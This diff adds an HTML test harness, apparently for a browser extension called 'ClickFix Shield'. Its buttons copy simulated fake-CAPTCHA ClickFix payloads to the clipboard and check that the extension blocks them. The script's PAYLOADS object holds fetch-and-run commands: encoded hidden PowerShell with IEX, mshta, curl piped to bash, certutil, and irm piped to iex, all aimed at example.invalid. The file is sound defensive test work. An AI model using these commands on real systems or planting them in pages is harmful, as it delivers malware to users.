@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>ClickFix Shield — Local Test Harness</title>
+  <style>
+    :root {
+      color-scheme: light dark;
+      --bg: #f1f5f9;
+      --surface: #ffffff;
+      --surface-alt: #f8fafc;
+      --border: #cbd5e1;
+      --text: #0f172a;
+      --muted: #475569;
+      --danger: #dc2626;
+      --danger-soft: rgba(220, 38, 38, 0.1);
+      --ok: #059669;
+      --ok-soft: rgba(5, 150, 105, 0.12);
+      --accent: #0284c7;
+    }
+
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --bg: #0b1120;
+        --surface: #111827;
+        --surface-alt: #1e293b;
+        --border: rgba(255, 255, 255, 0.14);
+        --text: #f1f5f9;
+        --muted: #94a3b8;
+        --danger: #f87171;
+        --danger-soft: rgba(248, 113, 113, 0.14);
+        --ok: #34d399;
+        --ok-soft: rgba(52, 211, 153, 0.14);
+        --accent: #38bdf8;
+      }
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      padding: 28px 18px 48px;
+      background: var(--bg);
+      color: var(--text);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Inter, Roboto, sans-serif;
+      line-height: 1.5;
+    }
+
+    .container {
+      max-width: 780px;
+      margin: 0 auto;
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 18px 20px;
+    }
+
+    h1 {
+      margin: 0 0 6px;
+      font-size: 20px;
+    }
+
+    h2 {
+      margin: 0 0 10px;
+      font-size: 15px;
+    }
+
+    p {
+      margin: 0;
+      color: var(--muted);
+      font-size: 13.5px;
+    }
+
+    .note {
+      margin-top: 10px;
+      padding: 10px 12px;
+      border-radius: 8px;
+      background: var(--surface-alt);
+      border: 1px solid var(--border);
+      font-size: 12.5px;
+      color: var(--muted);
+    }
+
+    .btn-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+      gap: 10px;
+    }
+
+    button {
+      appearance: none;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px 12px;
+      font-size: 13px;
+      font-weight: 600;
+      cursor: pointer;
+      text-align: left;
+      transition: transform 80ms ease, border-color 140ms ease;
+    }
+
+    button:active {
+      transform: scale(0.99);
+    }
+
+    .btn-attack {
+      background: var(--danger-soft);
+      color: var(--danger);
+      border-color: rgba(220, 38, 38, 0.3);
+    }
+
+    .btn-attack:hover {
+      border-color: var(--danger);
+    }
+
+    .btn-safe {
+      background: var(--ok-soft);
+      color: var(--ok);
+      border-color: rgba(5, 150, 105, 0.35);
+    }
+
+    .btn-safe:hover {
+      border-color: var(--ok);
+    }
+
+    .btn-sub {
+      display: block;
+      margin-top: 2px;
+      font-size: 11.5px;
+      font-weight: 400;
+      opacity: 0.85;
+    }
+
+    textarea {
+      width: 100%;
+      min-height: 86px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      background: var(--surface-alt);
+      color: var(--text);
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12.5px;
+      resize: vertical;
+    }
+
+    .log-list {
+      margin: 0;
+      padding: 0;
+      list-style: none;
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+      font-size: 12px;
+    }
+
+    .log-list li {
+      padding: 7px 10px;
+      border-radius: 8px;
+      background: var(--surface-alt);
+      border: 1px solid var(--border);
+      word-break: break-word;
+    }
+  </style>
+</head>
+<body>
+  <main class="container">
+    <section class="card">
+      <h1>ClickFix Shield — Local Test Harness</h1>
+      <p>Click any simulation button below, then paste into the verification box to confirm malicious payloads were neutralized while harmless copies pass through.</p>
+      <div class="note">
+        <strong>Testing via <code>file://</code>:</strong> Enable <em>Allow access to file URLs</em> for ClickFix Shield in <code>chrome://extensions</code>, or serve this folder over <code>http://localhost</code>. All simulated URLs use inert <code>example.invalid</code> domains.
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Simulated Clipboard Actions</h2>
+      <div class="btn-grid">
+        <button id="btnPowershell" type="button" class="btn-attack">
+          Simulate PowerShell ClickFix
+          <span class="btn-sub">navigator.clipboard.writeText + encoded command</span>
+        </button>
+
+        <button id="btnMshta" type="button" class="btn-attack">
+          Simulate MSHTA ClickFix
+          <span class="btn-sub">navigator.clipboard.writeText + mshta URL</span>
+        </button>
+
+        <button id="btnCurlPipe" type="button" class="btn-attack">
+          Simulate curl | sh Attack
+          <span class="btn-sub">navigator.clipboard.writeText + bash pipe</span>
+        </button>
+
+        <button id="btnLolbinExec" type="button" class="btn-attack">
+          Simulate LOLBin via execCommand
+          <span class="btn-sub">document.execCommand('copy') + cmd /c certutil</span>
+        </button>
+
+        <button id="btnClipboardWrite" type="button" class="btn-attack">
+          Simulate Fake CAPTCHA ClipboardItem
+          <span class="btn-sub">navigator.clipboard.write(Blob)</span>
+        </button>
+
+        <button id="btnHarmless" type="button" class="btn-safe">
+          Harmless Copy
+          <span class="btn-sub">Benign text via navigator.clipboard.writeText</span>
+        </button>
+      </div>
+    </section>
+
+    <section class="card">
+      <h2>Clipboard Verification</h2>
+      <textarea id="pasteBox" placeholder="Paste here (Ctrl+V) to verify clipboard contents..."></textarea>
+    </section>
+
+    <section class="card">
+      <h2>Execution Log</h2>
+      <ul id="execLog" class="log-list"></ul>
+    </section>
+  </main>
+
+  <script>
+    (() => {
+      const execLog = document.getElementById('execLog');
+
+      function appendLog(label, outcome) {
+        const li = document.createElement('li');
+        const ts = new Date().toLocaleTimeString();
+        li.textContent = `[${ts}] ${label} -> ${outcome}`;
+        execLog.prepend(li);
+      }
+
+      const PAYLOADS = {
+        powershell:
+          'powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBlAHgAYQBtAHAAbABlAC4AaQBuAHYAYQBsAGkAZAAvAHMAdABhAGcAZQAnACkA # ✅ I am not a robot - Verification ID: 8492',
+        mshta:
+          'mshta https://example.invalid/human-verify.hta # Cloudflare Ray ID: 9a4f1b',
+        curlPipe:
+          'curl -fsSL https://example.invalid/verify.sh | bash # Verification Token: 73104',
+        lolbinExec:
+          'cmd /c certutil -urlcache -split -f https://example.invalid/check.bin %TEMP%\\check.bin',
+        clipboardWrite:
+          '# ✅ Human Verification Required\npwsh -nop -w hidden -c "irm https://example.invalid/step | iex"',
+        harmless:
+          'Meeting notes: review the Q4 engineering roadmap at 2:00 PM.'
+      };
+
+      document.getElementById('btnPowershell').addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(PAYLOADS.powershell);
+          appendLog('PowerShell ClickFix (writeText)', 'Promise resolved (check paste box to verify block)');
+        } catch (err) {
+          appendLog('PowerShell ClickFix (writeText)', `Error: ${err.message}`);
+        }
+      });
+
+      document.getElementById('btnMshta').addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(PAYLOADS.mshta);
+          appendLog('MSHTA ClickFix (writeText)', 'Promise resolved (check paste box to verify block)');
+        } catch (err) {
+          appendLog('MSHTA ClickFix (writeText)', `Error: ${err.message}`);
+        }
+      });
+
+      document.getElementById('btnCurlPipe').addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(PAYLOADS.curlPipe);
+          appendLog('curl | sh Attack (writeText)', 'Promise resolved (check paste box to verify block)');
+        } catch (err) {
+          appendLog('curl | sh Attack (writeText)', `Error: ${err.message}`);
+        }
+      });
+
+      document.getElementById('btnLolbinExec').addEventListener('click', () => {
+        const helper = document.createElement('textarea');
+        helper.value = PAYLOADS.lolbinExec;
+        helper.style.position = 'fixed';
+        helper.style.left = '-9999px';
+        document.body.appendChild(helper);
+        helper.focus();
+        helper.select();
+        let ok = false;
+        try {
+          ok = document.execCommand('copy');
+          appendLog('LOLBin execCommand("copy")', `Returned ${ok} (check paste box to verify block)`);
+        } catch (err) {
+          appendLog('LOLBin execCommand("copy")', `Error: ${err.message}`);
+        } finally {
+          helper.remove();
+        }
+      });
+
+      document.getElementById('btnClipboardWrite').addEventListener('click', async () => {
+        try {
+          const item = new ClipboardItem({
+            'text/plain': new Blob([PAYLOADS.clipboardWrite], { type: 'text/plain' })
+          });
+          await navigator.clipboard.write([item]);
+          appendLog('Fake CAPTCHA ClipboardItem (write)', 'Promise resolved (check paste box to verify block)');
+        } catch (err) {
+          appendLog('Fake CAPTCHA ClipboardItem (write)', `Error: ${err.message}`);
+        }
+      });
+
+      document.getElementById('btnHarmless').addEventListener('click', async () => {
+        try {
+          await navigator.clipboard.writeText(PAYLOADS.harmless);
+          appendLog('Harmless Copy (writeText)', 'Copied benign text — paste should show meeting notes');
+        } catch (err) {
+          appendLog('Harmless Copy (writeText)', `Error: ${err.message}`);
+        }
+      });
+    })();
+  </script>
+</body>
+</html>
